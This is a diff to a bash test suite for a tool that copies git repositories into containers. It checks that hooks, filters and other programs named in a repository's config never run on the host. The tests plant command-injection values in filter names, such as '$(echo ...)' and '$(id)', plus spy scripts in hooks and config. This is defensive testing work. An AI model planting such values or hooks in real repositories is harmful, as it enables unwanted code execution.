@@ -20,9 +20,10 @@ SCRIPT="$ENGINE_DIR/copy-make.sh" JUDGE="$ENGINE_DIR/copy-judge.sh"
 # shellcheck source=portability.sh
 source "$(dirname "${BASH_SOURCE[0]}")/portability.sh"
 
-fails=0
+fails=0 skips=0
 pass() { printf 'PASS: %s\n' "$1"; }
 fail() { printf 'FAIL: %s\n' "$1"; fails=$((fails + 1)); }
+skip() { printf 'SKIP: %s\n' "$1"; skips=$((skips + 1)); }      # what cannot be asked on this machine, and why
 
 [[ -f "$SCRIPT" ]] || { printf 'SCAFFOLD-FAILED: no copy-make.sh under %s\n' "$ENGINE_DIR"; exit 1; }
 command -v git >/dev/null 2>&1 || { printf 'SCAFFOLD-FAILED: no git\n'; exit 1; }
@@ -86,35 +87,41 @@ clone "$TMP/world.git" "$TMP/world"
 
 # snap <folder>: a digest of its names, contents, modes and times.
 snap() { (cd "$1" && COPYFILE_DISABLE=1 tar --format=ustar -cf - . 2>/dev/null) > "$TMP/snap.tar"; p_sha1 "$TMP/snap.tar"; }
-# make [<arguments>]: copies O to C, which has O's name. OUT is what the script
+# make [<arguments>]: copies O to C, which has O's name, and what is for a container alone to
+# S (make_bare: without that). OUT is what the script
 # said on stdout, RC its status (124: it hung), $TMP/err what it said on stderr. LIMIT is
 # when it counts as hanging, in seconds: `LIMIT=600 make` where there is much to do, since a
 # busy machine can take many times as long as an idle one.
-RUNS=0 CHANGED=0 OUT="" RC=0 C="" LIMIT=60
-make() {
+RUNS=0 CHANGED=0 OUT="" RC=0 C="" S="" LIMIT=60
+make() { S="$(mktemp -d "$TMP/copies/for.XXXXXX")/for container"; make_bare --for-container="$S" "$@"; }
+make_bare() {
   local f before="" after=""
   C="$TMP/copies/$(( ++RUNS ))/${O##*/}"; mkdir -p "${C%/*}"
+  [[ "${1:-}" == --for-container=* ]] || S=""
   for f in "$O" "${WATCH[@]}"; do before+=" $(snap "$f")"; done
   touch "$TMP/stamp"
-  OUT="$(p_timeout "$LIMIT" "$SCRIPT" "$O" "$C" "$@" 2>"$TMP/err")"; RC=$?
+  OUT="$(p_timeout "$LIMIT" "$SCRIPT" "$O" "$C" "$@" 2>"$TMP/err")"; RC=$?; apart
   for f in "$O" "${WATCH[@]}"; do after+=" $(snap "$f")"; done
   # What was written and put back shows in the time of its entry, which nobody can set.
   f="$(find "$O" "${WATCH[@]}" -cnewer "$TMP/stamp" 2>/dev/null)"
   [[ "$before" == "$after" && -z "$f" ]] || { CHANGED=$(( CHANGED + 1 )); fail "same_original: ${O##*/} was changed: ${f:-by its times or contents}"; }
 }
+# The remotes here are folders on this machine, of which each copy says one thing: that goes to
+# $TMP/push, so that a case can ask for what else is said.
+apart() { grep '^WARNING: push from the container, ' "$TMP/err" > "$TMP/push"; grep -v '^WARNING: push from the container, ' "$TMP/err" > "$TMP/err.rest"; mv "$TMP/err.rest" "$TMP/err"; }
 said() { tr '\n' ' ' < "$TMP/err"; }
 # What lies outside of every original has the word LEAK in it, and must not turn up.
 OUTSIDE="$TMP/outside"; mkdir -p "$OUTSIDE"
-leaks() { grep -rl LEAK "$C" 2>/dev/null; find "$C" -name '*LEAK*' 2>/dev/null; }
+leaks() { grep -rl LEAK "$C" ${S:+"$S"} 2>/dev/null; find "$C" ${S:+"$S"} -name '*LEAK*' 2>/dev/null; }
 # leads_back: what in the copy leads to the original.
 leads_back() {
   local f
   find "$C" -type f -links +1 2>/dev/null
   find "$C" \( -name alternates -o -name commondir \) -path '*.git/*' 2>/dev/null
-  grep -rlF -e "$TMP/orig/" -e "$TMP_REAL/orig/" -- "$C/.git" 2>/dev/null
+  grep -rlF -e "$TMP/orig/" -e "$TMP_REAL/orig/" -- "$C/.git" ${S:+"$S"} 2>/dev/null
   while IFS= read -r f; do
     [[ "$(readlink "$f")/" != "$TMP/orig/"* && "$(readlink "$f")/" != "$TMP_REAL/orig/"* ]] || printf '%s\n' "$f"
-  done < <(find "$C" -type l 2>/dev/null)
+  done < <(find "$C" ${S:+"$S"} -type l 2>/dev/null)
 }
 # stands <what> [<record of copy-judge.sh>…]: the copy was made, git status is
 # empty, nothing in it leads back, and copy-judge.sh prints these records (by
@@ -135,7 +142,7 @@ stands() {
 }
 # refused <what> <status> <stdout> <text on stderr>: nothing is left behind.
 refused() {
-  if [[ "$RC" == "$2" && "$OUT" == "$3" && ! -e "$C" && ! -L "$C" && "$(said)" == *"$4"* ]]; then pass "$1"
+  if [[ "$RC" == "$2" && "$OUT" == "$3" && ! -e "$C" && ! -L "$C" && ! -e "$S" && "$(said)" == *"$4"* ]]; then pass "$1"
   else fail "$1 (rc=$RC, stdout: $OUT, stderr: $(said), $(ls -d "$C" 2>&1))"; fi
 }
 is() {  # <what> <expected> <got>
@@ -144,10 +151,28 @@ is() {  # <what> <expected> <got>
 # advice: runs in O what the last run said to run there, which is on a line of its own.
 advice() {
   local line; line="$(sed -n 's/^  //p' "$TMP/err" | tail -n 1)"
-  [[ -n "$line" ]] && (cd "$O" && bash -c "$line") </dev/null >"$TMP/g.out" 2>&1 || fail "the advice does not work: $line: $(tr '\n' ' ' < "$TMP/g.out")"
+  [[ -n "$line" ]] && (cd "$O" && p_timeout 60 bash -c "$line") </dev/null >"$TMP/g.out" 2>&1 || fail "the advice does not work: $line: $(tr '\n' ' ' < "$TMP/g.out")"
 }
 no_file() { if [[ ! -e "$C/$2" && ! -L "$C/$2" ]]; then pass "$1"; else fail "$1: $2 is in the copy"; fi; }
 c() { git -C "$C" "$@" 2>&1; }
+s() { git config --file "$S/config" --no-includes "$@" 2>&1; }      # what a container has as .git/config
+# as_said: runs in the copy the git submodule command that the last run said a container is to use.
+as_said() {
+  local line; line="$(sed -n 's/.*In a container this gets [^:]*: \(git .*update --init[^.]*\)\..*/\1/p' "$TMP/err" | head -n 1)"
+  [[ -n "$line" ]] && (cd "$C" && bash -c "$line") </dev/null >"$TMP/g.out" 2>&1 || fail "what a message says for a container does not work: $line: $(tr '\n' ' ' < "$TMP/g.out")"
+}
+# changed_script <sed expression>…: SCRIPT is a copy of it with these, until script_again: for the
+# limits, which nobody can wait for here, and for a disk that does not answer.
+changed_script() {
+  local f dir; dir="$(mktemp -d "$TMP/changed.XXXXXX")"
+  for f in "$ENGINE_DIR"/*; do ln -s "$f" "$dir/"; done; rm -f "${dir:?}/copy-make.sh"
+  sed "$@" "$ENGINE_DIR/copy-make.sh" > "$dir/copy-make.sh"; chmod +x "$dir/copy-make.sh"; SCRIPT="$dir/copy-make.sh"
+  cmp -s "$SCRIPT" "$ENGINE_DIR/copy-make.sh" && fail "changed_script: the premise, something is changed: $*"
+}
+script_again() { SCRIPT="$ENGINE_DIR/copy-make.sh"; }
+# mounted: gives the copy what a container has mounted over it, by the list that says so.
+mounted() { local f; while IFS= read -r f; do rm -rf "${C:?}/.git/${f:?}"; cp -Rp "$S/$f" "$C/.git/$f" || fail "mounted: $f"; done < "$S/mounts"; }
+NOWHERE=file:///nonexistent/ai-containers       # in the copy's own settings, for every address on this machine
 
 # ── What a copy is ───────────────────────────────────────────────────────────
 
@@ -157,13 +182,13 @@ g "$O" tag -am ann v1; g "$O" push -q origin main v1
 make
 stands "plain"
 is "plain: the same history" "$(git -C "$O" log --format='%H %s' origin/main)" "$(c log --format='%H %s')"
-is "plain: origin is the remote" "$R" "$(c remote get-url origin)"
+is "plain: origin is the remote, for a container; the copy's own settings have no address on this machine" "$R $NOWHERE" "$(s remote.origin.url) $(c remote get-url origin)"
 is "plain: every ref the remote has, and no other" \
   "refs/ai-containers/known/tags/v1 refs/heads/main refs/remotes/origin/HEAD refs/remotes/origin/main refs/tags/v1" \
   "$(c for-each-ref --format='%(refname)' | tr '\n' ' ' | sed 's/ $//')"
 is "plain: a tag is the same object" "$(git -C "$O" rev-parse v1)" "$(c rev-parse v1)"
 is "plain: git finds nothing wrong with it" "" "$(c fsck --full --no-dangling --no-progress)"
-is "plain: nothing is said" "" "$(said)"
+is "plain: that is said, and nothing else" " WARNING: push from the container, not from the copy on the host: an address there that does not plainly lead to another machine is left out, since git would run what a container can have written: remote.origin.url" "$(said) $(cat "$TMP/push")"
 # As a clone has it: judged later, a log whose beginning is gone would make every
 # commit look like one made here.
 is "plain: the log of HEAD begins with the copy" "clone:" "$(awk 'NR == 1 && $1 ~ /^0+$/ { sub(/^[^\t]*\t/, ""); print $1 }' "$C/.git/logs/HEAD")"
@@ -176,9 +201,11 @@ newest() {  # <folder> <pattern> <pattern to leave out>: the youngest file's tim
 }
 (( $(newest "$C" '*/index' x) > $(newest "$C" '*' '*/.git/*') )) && pass "index_newer: by a second at least" \
   || fail "index_newer: the index is no newer than the files"
+# The settings are the last that is written once git is done.
+(( $(newest "$C" '*/.git/index' x) > $(newest "$C" '*/.git/config' x) )) && pass "index_newer: also than what came after git" || fail "index_newer: the index has the date that git gave it"
 
 clone "$R" "$TMP/other"; commit_in "$TMP/other" theirs.txt; g "$TMP/other" push -q origin main
-g "$C" pull -q; is "pull_and_push: git pull brings the remote's commit" "theirs.txt" "$(cat "$C/theirs.txt")"
+mounted; g "$C" pull -q; is "pull_and_push: git pull brings the remote's commit" "theirs.txt" "$(cat "$C/theirs.txt")"
 commit_in "$C" ours.txt; g "$C" push -q
 is "pull_and_push: git push brings ours to its main" "$(c rev-parse HEAD)" "$(git -C "$R" rev-parse main)"
 
@@ -237,21 +264,21 @@ stands "no_origin_head: where it names a branch that is gone" 'HEAD|.|master'
 is "no_origin_head: of which nothing is said" "" "$(said)"
 g "$O" remote set-head origin -d; g "$O" push -q origin main:main
 make
-refused "no_origin_head: both" 1 "" "This says that it is main, without starting git"
+refused "no_origin_head: both" 5 "" "This says that it is main, without starting git"
 advice; make
 stands "no_origin_head: both, after what it says to run"
 g "$O" remote set-head origin -d
 g "$O" push -q origin :main :master main:trunk; g "$O" remote prune origin
 make
-refused "no_origin_head: neither" 1 "" "This says that it is trunk, without starting git"
+refused "no_origin_head: neither" 5 "" "This says that it is trunk, without starting git"
 world never_fetched; g "$O" update-ref -d refs/remotes/origin/main; g "$O" remote set-head origin -d
 make
-refused "no_origin_head: nothing was fetched yet" 1 "" 'git fetch origin && git remote set-head origin -a'
+refused "no_origin_head: nothing was fetched yet" 5 "" ' remote set-head origin -a'
 advice; make
 stands "no_origin_head: nothing was fetched yet, after what it says to run"
 world single_branch; g "$O" push -q origin main:develop; O="$TMP/orig/single_branch_of"; clone "$R" "$O" --single-branch -b develop
 make
-refused "no_origin_head: a clone of another branch alone" 1 "" "git remote set-branches origin '*' && git fetch origin && git remote set-head origin -a"
+refused "no_origin_head: a clone of another branch alone" 5 "" " remote set-branches --add origin '*' && "
 advice; make
 stands "no_origin_head: a clone of another branch alone, after what it says to run"
 
@@ -277,9 +304,14 @@ printf 'local-notes\n' >> "$O/.git/info/exclude"; printf 'x\n' > "$O/local-notes
 make
 stands "settings"
 want="$(keys "$O/.git/config" | grep -v '^branch\.feat/x\.\|^branch\.main\.remote\|^branch\.main\.merge\|^core\.worktree'; printf 'branch.main.remote=origin\nbranch.main.merge=refs/heads/main\n')"
-is "settings: each one, but those of other branches" "$(LC_ALL=C sort <<< "$want")" "$(keys "$C/.git/config")"
-is "settings: a name with everything in it" "$odd" "$(c config user.name)"
-is "settings: a hook and its mode" "750" "$(p_stat_mode "$C/.git/hooks/pre-commit")"
+is "settings: each one, but those of other branches" "$(LC_ALL=C sort <<< "$want")" "$(keys "$S/config")"
+is "settings: a name with everything in it" "$odd" "$(s user.name)"
+is "settings: a hook and its mode" "750" "$(p_stat_mode "$S/hooks/pre-commit")"
+is "settings: what a container needs of them has a list" "config hooks" "$(tr '\n' ' ' < "$S/mounts" | sed 's/ $//')"
+# The copy's own are read on the host too, where an editor runs git by itself: of them it has
+# those that run nothing and name no file, and of the hooks none.
+want="$(keys "$C/.git/config" | grep -v '^core\.\(bare\|filemode\|ignorecase\|precomposeunicode\|symlinks\)='; ls -A "$C/.git/hooks")"
+is "settings: the copy's own" "branch.main.merge=refs/heads/main branch.main.remote=origin core.repositoryformatversion=0 remote.origin.fetch=+refs/heads/*:refs/remotes/origin/* remote.origin.fetch=+refs/pull/*/head:refs/remotes/origin/pr/* remote.origin.url=$NOWHERE remote.upstream.url=git@example.invalid:x/y.git user.email=me@example.invalid" "$(LC_ALL=C sort <<< "$want" | tr '\n' ' ' | sed 's/ $//')"
 is "settings: a filter was at work" "SMALL" "$(cat "$C/b.up")"
 is "settings: a file that only info/exclude hides" "x" "$(cat "$C/local-notes")"
 
@@ -299,7 +331,7 @@ make
 unspied "made_in_session: a program that .git/config names does not run"
 stands "made_in_session"
 [[ "$(said)" == "NOTE: the filter x did not run,"*'global git configuration'*': n.md ' ]] && pass "made_in_session: which is said, with the file and what to do" || fail "made_in_session: which is said, with the file and what to do: $(said)"
-is "made_in_session: the file is as git stores it, the setting as it was" "note ran" "$(cat "$C/n.md") $(c config --local filter.x.smudge | grep -o ran | head -n 1)"
+is "made_in_session: the file is as git stores it, the setting as it was" "note ran" "$(cat "$C/n.md") $(s filter.x.smudge | grep -o ran | head -n 1)"
 # Such a filter does not stand in the way of the user's own of that name. One that is set
 # to nothing runs nothing, and switches the user's off.
 globally filter.x.smudge 'tr a-z A-Z'
@@ -316,16 +348,21 @@ make
 unspied "included: a filter from a file that .git/config includes, or from config.worktree, does not run"
 stands "included"
 [[ "$(said)" == NOTE:*up*b.up*'1 more'* ]] && pass "included: which is said, with a file" || fail "included: which is said, with a file: $(said)"
-is "included: the file is as git stores it, the setting as it was" "small ../mine.conf" "$(cat "$C/b.up") $(c config --local include.path)"
-is "included: its settings are not in the copy's own" "" "$(git config --file "$C/.git/config" --get-regexp '^filter\.up\.clean')"
+is "included: the file is as git stores it, the setting as it was" "small ../mine.conf" "$(cat "$C/b.up") $(s include.path)"
+is "included: its settings are not in the copy's own" "" "$(keys "$C/.git/config" | grep '^\(filter\|include\)')$(s --get-regexp '^filter\.up\.clean')"
 g "$O" rm -q b.up c.up; g "$O" commit -qm less; g "$O" push -q origin main; rm -f "${TMP:?}/ran"
 make
 is "included: where no file asks for it, nothing is said" "" "$(said)"
+# One that only the included file has: nobody reads that here, but the file is not as it should be.
+world included_alone; g "$O" config include.path ../mine.conf; spied "$O/mine.conf" included; commit_in "$O" .gitattributes '*.up filter=up'; commit_in "$O" b.up small; g "$O" push -q origin main; rm -f "${TMP:?}/ran"
+make
+unspied "included: nor one that nothing but the included file names"
+[[ "$(said)" == 'NOTE: the filter up did not run: no program is known for it.'*': b.up ' && "$(cat "$C/b.up")" == small ]] && pass "included: which is said too, with the file" || fail "included: which is said too, with the file: $(said)"
 world config_link; mv "$O/.git/config" "$O/config.env"; ln -s ../config.env "$O/.git/config"; spied "$O/config.env" linked
 commit_in "$O" .gitattributes '*.up filter=up'; commit_in "$O" b.up small; g "$O" push -q origin main; rm -f "${TMP:?}/ran"
 make
 unspied "config_link: nor one from a .git/config that is a link into the working tree"
-stands "config_link"
+refused "config_link: without its settings there is no copy" 5 "" ".git/config is a link"
 # The user's own configuration, its includes among it, is nobody else's.
 world users; cp "$TMP/gitconfig" "$TMP/gitconfig.was"; git config --file "$TMP/gitconfig" include.path "$TMP/more.conf"
 git config --file "$TMP/more.conf" filter.up.smudge 'tr a-z A-Z'; git config --file "$TMP/more.conf" filter.up.clean 'tr A-Z a-z'
@@ -405,7 +442,7 @@ PL
   filtered filter_quiet ''; globally filter.up.process "$TMP/bin/speaks smudge error"
   make
   [[ "$RC" == 0 && "$(said)" == WARNING:*b.up* ]] && pass "filter_quiet: a process that fails without a word is said" || fail "filter_quiet: a process that fails without a word is said: $RC $(said)"
-else pass "filter_cleans: skipped, no perl"; fi
+else skip "filter_cleans: no perl"; fi
 # What the texts do not show: a program that the user's own filter comes to in the copy. An
 # agent has committed it, by names that only the disk or the shell puts together, and with a
 # filter of its own, so that it is written first.
@@ -421,10 +458,16 @@ done
 is "leads_back: the copy is made all the same, and that a filter did not work is said" "0 small WARNING" "$RC $(cat "$C/b.up") $(cut -d: -f1 "$TMP/err")"
 # As a process, and in a submodule, whose git directory names its folder.
 if perl -e 1 2>/dev/null; then
-  git config --file "$TMP/gitconfig" --unset filter.up.smudge; globally filter.up.process "sh aab/s.sh; $TMP/bin/speaks smudge error"; rm -f "${TMP:?}/ran"
-  make
-  unspied "leads_back: a process"
-  git config --file "$TMP/gitconfig" --unset filter.up.process
+  # It starts at the first file that asks for it, and git writes several files at a time, but
+  # none that has a filter. So the program needs one of its own to be there by then.
+  world leads_process; mkdir "$O/aaa"; printf '#!/bin/sh\necho "$0" >> "%s"\n' "$TMP/ran" > "$O/aaa/s.sh"; printf '*.up filter=up\naaa/* filter=plain\n' > "$O/.gitattributes"; printf 'small\n' > "$O/b.up"
+  g "$O" add .; g "$O" commit -qm s; g "$O" push -q origin main; g "$O" checkout -q --detach; g "$O" rm -rq aaa; g "$O" commit -qm less; globally filter.plain.smudge cat
+  for f in 'sh aaa/s.sh' 'T=aaa/s; sh $T.sh' 'sh "$OLDPWD"/aaa/s.sh'; do
+    globally filter.up.process "$f; $TMP/bin/speaks smudge error"; rm -f "${TMP:?}/ran"
+    make
+    unspied "leads_back: a process: $f"
+  done
+  O="$TMP/orig/leads_back"
 fi
 git clone -q "$O" "$TMP/leads" 2>/dev/null; g "$TMP/leads" checkout -q origin/main; git init -q --bare "$TMP/remote/leads.git"; g "$TMP/leads" push -q "$TMP/remote/leads.git" HEAD:refs/heads/main
 world leads_module; g "$O" submodule add -q "$TMP/remote/leads.git" sub; g "$O" commit -qm sub; g "$O" push -q origin main; g "$O/sub" rm -rq aaa aab aaa.sh
@@ -498,8 +541,14 @@ rm -f "$TMP/ran"
 make
 is "runs: the premise, the copy was made and the user's own filter ran" "0 SMALL" "$RC $(cat "$C/b.up")"
 unspied "runs: no hook, monitor, helper, driver or other program"
-# In the copy itself they stand as they stood, for the container.
-is "runs: they are in the copy's settings" "$TMP/bin/spy config core.sshCommand" "$(git config --file "$C/.git/config" --get-all core.sshCommand | head -n 1)"
+# A container gets them as they stood. In the copy itself, which an editor opens, there is none.
+is "runs: a container has them" "$TMP/bin/spy config core.sshCommand 6" "$(s --get-all core.sshCommand | head -n 1) $(find "$S/hooks" -type f ! -name '*.sample' | wc -l | tr -d ' ')"
+is "runs: the copy has none" "" "$(grep -r bin/spy "$C/.git")$(ls -A "$C/.git/hooks")"
+rm -f "${TMP:?}/ran"; for f in status diff log 'checkout -q --detach' 'commit -q --allow-empty -m x' 'pack-refs --all' gc; do GIT_CONFIG_GLOBAL=/dev/null git -C "$C" $f; done >/dev/null 2>&1
+unspied "runs: nor does a git that anybody starts in the copy on the host"
+# Without the option all of that is left out, and one line says so.
+make_bare
+is "runs: without --for-container that is said" 1 "$(grep -c "^WARNING: not in the copy, since git on the host would run what they name.*: the hook .* and [0-9]* more$" "$TMP/err")"
 # A filter's name is free text, too.
 world odd_filters; for f in 'a]$(echo x >> "'"$TMP/ran"'")' 'x"]`echo x >> '"$TMP/ran"'`' "a[\$(echo x >> $TMP/ran)]" '' '*' '/' 'git-crypt-' 'git-crypt-$(id)' 'lfs.x'; do
   git config --file "$O/.git/config" "filter.$f.smudge" '"git-crypt" smudge'; git config --file "$TMP/gitconfig" "filter.$f.process" "$TMP/bin/speaks clean error"; git config --file "$O/.git/config" "filter.$f.required" true
@@ -520,11 +569,11 @@ printf 'x\n' > "$O/linked-notes"
 make
 stands "exclude_link: an info/exclude that leads out of the original does not count, as in a container"
 no_file "exclude_link: so the file it hides stays out" linked-notes
-is "exclude_link: each of the two is said once" 2 "$(grep -c '^WARNING' "$TMP/err")"
+is "exclude_link: both are said, on one line" "1 1" "$(wc -l < "$TMP/err" | tr -d ' ') $(grep -c "^WARNING: links in the original's git directory are not followed.*\.git/info/[a-z]* and 1 more$" "$TMP/err")"
 mkdir "$O/shared"; printf 'linked-notes\nshared\n' > "$O/shared/exclude"; ln -sf ../../shared/exclude "$O/.git/info/exclude"; rm -f "${O:?}/.git/info/attributes"
 make
-stands "exclude_link: one that leads to a file in the original"
-is "exclude_link: counts, is a file in the copy, and nothing is said" "x file " "$(cat "$C/linked-notes") $([[ -f "$C/.git/info/exclude" && ! -L "$C/.git/info/exclude" ]] && echo file) $(said)"
+stands "exclude_link: nor does one that leads to a file in the original"
+is "exclude_link: which is said too" 1 "$(grep -c '^WARNING: .*\.git/info/exclude$' "$TMP/err")"
 
 # The file core.excludesFile names in the repository's own configuration counts
 # less than info/exclude, so its lines have to come first there. It has to lie in the
@@ -545,6 +594,25 @@ for f in "$TILDE/repo.ignore" "$HOME/repo.ignore"; do
   is "excludes_file: nothing of it is in the copy" "" "$(leaks)"
   [[ "$(said)" == "WARNING: core.excludesFile does not count,"*": $f "* ]] && pass "excludes_file: which is said" || fail "excludes_file: which is said: $(said)"
 done
+
+# A program in the PATH can be a link into the original, where a container can write.
+world program_is_a_link; mkdir "$O/tools" "$TMP/linked"; cp "$TMP/bin/spy" "$O/tools/git-crypt"; ln -s "$O/tools/git-crypt" "$TMP/linked/git-crypt"; rm -f "${TMP:?}/ran"
+commit_in "$O" .gitattributes '*.up filter=git-crypt'; commit_in "$O" b.up small; g "$O" push -q origin main; g "$O" config filter.git-crypt.smudge '"git-crypt" smudge'
+PATH="$TMP/linked:$PATH" make
+is "program_is_a_link: the repository asks for it" "0 small 1" "$RC $(cat "$C/b.up") $(grep -c '^NOTE: .*git-crypt is not in your PATH, or is there from the original' "$TMP/err")"
+g "$O" config --unset filter.git-crypt.smudge; globally filter.git-crypt.smudge '"git-crypt" smudge'
+PATH="$TMP/linked:$PATH" make
+is "program_is_a_link: so do the user's own settings" "0 small 1" "$RC $(cat "$C/b.up") $(grep -c '^NOTE: .*git-crypt in your PATH leads into the original' "$TMP/err")"
+unspied "program_is_a_link: it does not run"
+# What a filter of the user's own sees of the user's settings: nothing by which it would start
+# another program, or write elsewhere.
+world filter_sees; commit_in "$O" .gitattributes '*.up filter=up'; commit_in "$O" b.up small; g "$O" push -q origin main; rm -f "${TMP:?}/seen"
+for f in lfs.extension.x.smudge lfs.extension.x.clean lfs.storage lfs.customtransfer.x.path lfs.standalonetransferagent lfs.https://example.invalid.standalonetransferagent hook.x.command core.hooksPath core.fsmonitor url.x.insteadOf lfs.concurrenttransfers; do globally "$f" 1; done
+globally filter.up.smudge "git config --list --name-only >> '$TMP/seen'; cat"; g "$O" config lfs.storage "$O/elsewhere"
+make
+is "filter_sees: only what is harmless" "0 lfs.concurrenttransfers " "$RC $(grep '^lfs\.\|^hook\.\|^url\.\|^core\.\(hookspath\|fsmonitor\)' "$TMP/seen" | grep -v '^lfs\.\(url\|skipdownloaderrors\)$' | sort -u | grep -v '^core\.\(hookspath\|fsmonitor\)$' | tr '\n' ' ')"
+
+is "filter_sees: nor has a container the place of LFS files, which come from .git/lfs alone" "" "$(s lfs.storage)"
 
 # One that names no file overrules the user's own ignore file nevertheless.
 world excludes_missing; cp "$TMP/gitconfig" "$TMP/gitconfig.was"; printf '*.glob\n' > "$HOME/glob.ignore"; git config --file "$TMP/gitconfig" core.excludesFile "$HOME/glob.ignore"; printf 'x\n' > "$O/1.glob"
@@ -573,29 +641,29 @@ if git -C "$O" sparse-checkout set --cone --sparse-index in >/dev/null 2>&1; the
   make
   stands "sparse_index: a change in a file that is left out"
   no_file "sparse_index: it is not in the copy" out/deep/t.env
-else pass "sparse_index: skipped, this git has none"; fi
-# The same where the objects are another repository's. To unfold the index git asks for the
-# folders' objects, and gives their files a new date. And where only a commit that was not
-# pushed has such a folder, git cannot see that a changed file in there is a tracked one.
-world sparse_lender; mkdir -p "$O/in" "$O/out/deep"; commit_in "$O" in/a; commit_in "$O" out/deep/t.env; g "$O" push -q origin main; lender="$O"
-for f in pushed ours; do
-  O="$TMP/orig/sparse_$f" WATCH=("$lender"); clone "$lender" "$O" --shared; g "$O" remote set-url origin "$R"; g "$O" fetch -q; g "$O" remote set-head origin main
-  [[ "$f" == pushed ]] || { commit_in "$O" out/deep/new.env ours; commit_in "$O" out/deep/b ours; }
-  # Some gits begin with one after init alone; sdir is its mark in the file.
-  if { git -C "$O" sparse-checkout init --cone --sparse-index && git -C "$O" sparse-checkout set in; } >/dev/null 2>&1 && LC_ALL=C grep -q sdir "$O/.git/index"; then
-    mkdir -p "$O/out/deep"; for i in deep/t.env deep/new.env 1.env; do printf 'a change\n' > "$O/out/$i"; done; [[ "$f" == ours ]] || rm -f "${O:?}/out/deep/new.env"
-    make
-    stands "sparse_$f: a sparse index, and objects of another repository"
-    no_file "sparse_$f: a change in a tracked file is not in the copy" out/deep/t.env; no_file "sparse_$f: nor in another" out/deep/new.env
-    if [[ "$f" == pushed ]]; then is "sparse_pushed: an ignored file is" "a change" "$(cat "$C/out/1.env" 2>&1)"; is "sparse_pushed: of which nothing is said" "" "$(grep -v '^NOTE:.*takes objects' "$TMP/err")"
-    else [[ "$(said)" == *WARNING:*'cannot tell them from tracked ones'* ]] && pass "sparse_ours: that the ignored files are missing is said" || fail "sparse_ours: that the ignored files are missing is said: $(said)"; fi
-    is "sparse_$f: git finds nothing wrong with it" "" "$(c -c advice.sparseIndexExpanded=false fsck --full --no-dangling --no-progress)"
-  else pass "sparse_$f: skipped, this git has none"; fi
-done
+else skip "sparse_index: this git has none"; fi
+# Objects of another repository's, which a container can have named: there is no copy with them,
+# and what the message says to run ends that.
+world lender; commit_in "$O" b.txt; g "$O" push -q origin main; lender="$O"; O="$TMP/orig/borrower" WATCH=("$lender"); clone "$lender" "$O" --shared; g "$O" remote set-url origin "$R"; printf 'x\n' > "$O/1.env"
+# What nothing names is lost by an ordinary repack: here a stash that was dropped, in a pack.
+printf 'x\n' >> "$O/a.txt"; g "$O" stash; stashed="$(git -C "$O" rev-parse stash)"; g "$O" stash drop; git -C "$O" rev-list --objects "$stashed" --not HEAD | git -C "$O" pack-objects -q "$O/.git/objects/pack/pack" >/dev/null; g "$O" prune-packed
+for f in reference-transaction post-index-change pre-auto-gc; do cp "$TMP/bin/spy" "$O/.git/hooks/$f"; done; git config --file "$O/.git/config" extensions.worktreeConfig true; git config --file "$O/.git/config.worktree" core.fsmonitor "$TMP/bin/spy"; git config --file "$O/.git/config.worktree" core.hooksPath "$O/.git/hooks"; rm -f "${TMP:?}/ran"
+make
+refused "borrowed: objects of another repository" 5 "" "borrows objects from another repository, "
+advice; [[ ! -e "$O/.git/objects/info/alternates" ]] || fail "borrowed: the advice leaves them borrowed"
+unspied "borrowed: the advice runs nothing that a container can have written"
+git -C "$O" cat-file -e "$stashed" 2>/dev/null && pass "borrowed: and loses nothing, a dropped stash neither" || fail "borrowed: and loses nothing, a dropped stash neither"
+rm -f "${O:?}/.git/config.worktree"; for f in reference-transaction post-index-change pre-auto-gc; do rm -f "${O:?}/.git/hooks/${f:?}"; done
+make
+stands "borrowed: after what it says to run"
+is "borrowed: with its history and its ignored files" "2 x" "$(c rev-list --count HEAD) $(cat "$C/1.env")"
+g "$O" submodule add -q "$TMP/remote/leaf0.git" sub; g "$O" commit -qm sub; g "$O" push -q origin main; printf '%s\n' "$lender/.git/objects" > "$O/.git/modules/sub/objects/info/alternates"
+make
+refused "borrowed: in a submodule" 5 "" "modules/sub borrows objects from another repository, "
 # What main tracks and the original's branch does not, and ignores, in a folder that is left
 # out: git writes nothing there, so what came as ignored would stand in the copy as a change.
 # The file itself, with other content and with main's, a folder in its place, and a link on
-# its way. What nobody tracks comes, a file beside them and one in the place of a submodule.
+# its way; and what lies in the place of a submodule. A file beside them that nobody tracks comes.
 left_out_ones() {  # <repository>: its branch goes without them, and they lie there
   g "$1" rm -rq --cached out/t.env out/deep/same.env out/f.env out/l.env out/sub; g "$1" commit -qm less
   { git -C "$1" sparse-checkout init --cone "$2" && git -C "$1" sparse-checkout set in; } >/dev/null 2>&1; rm -rf "${1:?}/out"; mkdir -p "$1"/out/{deep,f.env,sub}; printf 'x\n' > "$1/out/sub/1.env"
@@ -606,19 +674,19 @@ for f in --no-sparse-index --sparse-index; do
   world "left_out$f"; mkdir -p "$O/in"; commit_in "$O" in/a; for i in t.env deep/same.env f.env l.env/x b; do commit_in "$O" "out/$i" main; done
   g "$O" update-index --add --cacheinfo "160000,$(git -C "$O" rev-parse HEAD),out/sub"; g "$O" commit -qm sub; g "$O" push -q origin main; g "$O" checkout -qb feat/x
   left_out_ones "$O" "$f"
-  if [[ "$f" == --sparse-index ]] && ! LC_ALL=C grep -q sdir "$O/.git/index"; then chmod 755 "$O/out/deep"; pass "left_out: skipped, this git has no sparse index"; continue; fi
+  if [[ "$f" == --sparse-index ]] && ! LC_ALL=C grep -q sdir "$O/.git/index"; then chmod 755 "$O/out/deep"; skip "left_out: this git has no sparse index"; continue; fi
   make
   stands "left_out: files main has in a folder that its sparse checkout leaves out, $f"
-  is "left_out: there is only what nobody tracks, and no folder with nothing in it" "out out/plain.env out/sub out/sub/1.env" "$(cd "$C" && find out | LC_ALL=C sort | tr '\n' ' ' | sed 's/ $//')"
-  is "left_out: the others are said" "NOTE: 1 out/deep/same.env and 3 more" "$(cut -c1-5 "$TMP/err") $(wc -l < "$TMP/err" | tr -d ' ') $(sed 's/.*: //' "$TMP/err")"
+  is "left_out: there is only what nobody tracks, and no folder with nothing in it" "out out/plain.env" "$(cd "$C" && find out | LC_ALL=C sort | tr '\n' ' ' | sed 's/ $//')"
+  is "left_out: the others are said" "NOTE: 1 out/deep/ and 4 more" "$(cut -c1-5 "$TMP/err") $(wc -l < "$TMP/err" | tr -d ' ') $(sed 's/.*: //; s/same\.env//' "$TMP/err")"
   is "left_out: what a link among them leads to is as it was" "safe" "$(cat "$OUTSIDE_IT/x")"
   chmod 755 "$O/out/deep"
 done
